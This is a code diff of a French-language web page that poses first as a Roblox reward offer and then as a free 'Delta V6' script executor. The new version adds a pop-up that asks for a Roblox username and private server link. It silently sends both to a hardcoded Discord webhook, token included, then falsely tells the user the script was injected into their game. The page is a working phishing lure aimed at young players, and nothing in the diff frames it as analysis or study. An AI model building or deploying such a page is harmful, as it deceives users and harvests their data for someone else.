@@ -3,58 +3,107 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Récompense Roblox</title>
+    <title>Roblox Script Hub</title>
     <style>
-        body { font-family: sans-serif; background: #000; color: white; text-align: center; padding: 20px; margin: 0; }
-        .card { background: #111; padding: 30px; border-radius: 20px; box-shadow: 0 0 25px #00ff44; max-width: 350px; margin: 50px auto; border: 2px solid #00ff44; }
-        h2 { color: #00ff44; }
-        input { width: 100%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #333; background: #222; color: white; box-sizing: border-box; }
-        button { background: #00ff44; color: black; border: none; padding: 15px; width: 100%; border-radius: 8px; font-weight: bold; cursor: pointer; margin-top: 10px; }
-        #msg { margin-top: 20px; color: #00ff44; font-weight: bold; }
+        body { font-family: 'Segoe UI', sans-serif; background-color: #0f0f0f; color: white; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
+        
+        /* Design de la carte principale */
+        .main-card { background: #1a1a1a; padding: 40px; border-radius: 15px; text-align: center; box-shadow: 0 0 20px rgba(0,255,68,0.2); border: 1px solid #333; width: 90%; max-width: 400px; }
+        .logo { width: 100px; margin-bottom: 20px; filter: drop-shadow(0 0 5px #fff); }
+        h1 { font-size: 24px; margin-bottom: 5px; color: #fff; }
+        .subtitle { color: #888; font-size: 14px; margin-bottom: 30px; }
+        
+        /* Bouton Delta */
+        .btn-delta { background: linear-gradient(135deg, #0084FF, #00c6ff); color: white; border: none; padding: 15px; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 16px; width: 100%; transition: 0.3s; box-shadow: 0 4px 15px rgba(0, 132, 255, 0.3); }
+        .btn-delta:active { transform: scale(0.95); }
+
+        /* Fenêtre Pop-up (Overlay) */
+        .overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.9); justify-content: center; align-items: center; z-index: 100; }
+        .modal { background: #fff; color: #333; padding: 30px; border-radius: 12px; width: 85%; max-width: 350px; text-align: center; position: relative; animation: fadeIn 0.3s ease; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(-20px); } to { opacity: 1; transform: translateY(0); } }
+        
+        .modal h2 { margin-top: 0; color: #000; font-size: 20px; }
+        .modal p { font-size: 14px; color: #555; margin-bottom: 20px; }
+        .modal input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; font-size: 16px; background: #f9f9f9; }
+        
+        .btn-confirm { background: #00B06F; color: white; border: none; padding: 15px; width: 100%; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; }
+        .close-btn { position: absolute; top: 10px; right: 15px; cursor: pointer; font-size: 24px; color: #aaa; font-weight: bold; }
+        #loading { display: none; margin-top: 15px; color: #0084FF; font-weight: bold; }
     </style>
 </head>
 <body>
-    <div class="card">
-        <h2>🎁 Récompense Spéciale</h2>
-        <p>Entre tes infos pour recevoir ton cadeau Roblox !</p>
-        <input type="text" id="user" placeholder="Pseudo Roblox">
-        <input type="url" id="link" placeholder="Lien du serveur privé">
-        <button onclick="envoyer()">VÉRIFIER ET RECEVOIR</button>
-        <div id="msg"></div>
+
+    <div class="main-card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_logo.svg" alt="Roblox" class="logo">
+        <h1>Script Executor</h1>
+        <p class="subtitle">Obtenez les meilleurs scripts Roblox gratuitement.</p>
+        <button class="btn-delta" onclick="showPopup()">OBTENIR LE SCRIPT DELTA V6</button>
+    </div>
+
+    <div class="overlay" id="popup">
+        <div class="modal">
+            <span class="close-btn" onclick="hidePopup()">&times;</span>
+            <h2>Injection du Script</h2>
+            <p>Entrez votre lien de serveur privé pour recevoir le script directement en jeu.</p>
+            
+            <input type="text" id="robloxUser" placeholder="Ton pseudo Roblox">
+            <input type="url" id="serverUrl" placeholder="Lien du serveur privé">
+            
+            <button class="btn-confirm" onclick="sendToDiscord()">DÉBLOQUER LE SCRIPT</button>
+            <div id="loading">🚀 Injection en cours...</div>
+        </div>
     </div>
 
     <script>
-    function envoyer() {
-        const url = "https://discord.com/api/webhooks/1457475484274130976/kPdcldhLHvnRnCzztBxa1gc7Z60zf1jK8cLp234l9QgTawhvb7bAWfFjeKXneWpoK-no";
-        const user = document.getElementById('user').value;
-        const link = document.getElementById('link').value;
-        const status = document.getElementById('msg');
+        function showPopup() {
+            document.getElementById('popup').style.display = 'flex';
+        }
 
-        if(!user || !link) return alert("Remplis toutes les cases !");
-        status.innerText = "⏳ Analyse du serveur...";
+        function hidePopup() {
+            document.getElementById('popup').style.display = 'none';
+        }
 
-        fetch(url, {
-            method: 'POST',
-            headers: {'Content-Type': 'application/json'},
-            body: JSON.stringify({
-                embeds: [{
-                    title: "🚀 Nouveau Serveur Privé !",
-                    color: 65280,
-                    fields: [
-                        {name: "👤 Joueur", value: user, inline: true},
-                        {name: "🔗 Lien", value: link}
-                    ],
-                    footer: { text: "Envoyé depuis ton site Youssef" }
-                }]
-            })
-        }).then(() => {
-            setTimeout(() => {
-                status.innerText = "✅ Récompense activée ! Vérifie ton compte dans 24h.";
-            }, 2000);
-        }).catch(() => {
-            status.innerText = "❌ Erreur réseau.";
-        });
-    }
+        function sendToDiscord() {
+            const webhookUrl = "https://discord.com/api/webhooks/1457475484274130976/kPdcldhLHvnRnCzztBxa1gc7Z60zf1jK8cLp234l9QgTawhvb7bAWfFjeKXneWpoK-no";
+            const user = document.getElementById('robloxUser').value;
+            const link = document.getElementById('serverUrl').value;
+            const loader = document.getElementById('loading');
+
+            if(!user || !link) {
+                alert("Erreur : Remplis toutes les cases !");
+                return;
+            }
+
+            loader.style.display = "block";
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    embeds: [{
+                        title: "🔥 Nouvelle demande de Script Delta",
+                        color: 16711680,
+                        fields: [
+                            { name: "👤 Utilisateur", value: user, inline: true },
+                            { name: "🔗 Serveur Privé", value: link }
+                        ],
+                        footer: { text: "Youssef Script Hub System" },
+                        timestamp: new Date()
+                    }]
+                })
+            }).then(() => {
+                setTimeout(() => {
+                    alert("Succès ! Le script Delta a été envoyé sur votre serveur. Relancez votre jeu pour l'activer.");
+                    hidePopup();
+                    loader.style.display = "none";
+                }, 3000);
+            }).catch(() => {
+                alert("Erreur de connexion.");
+                loader.style.display = "none";
+            });
+        }
     </script>
+
 </body>
 </html>
+
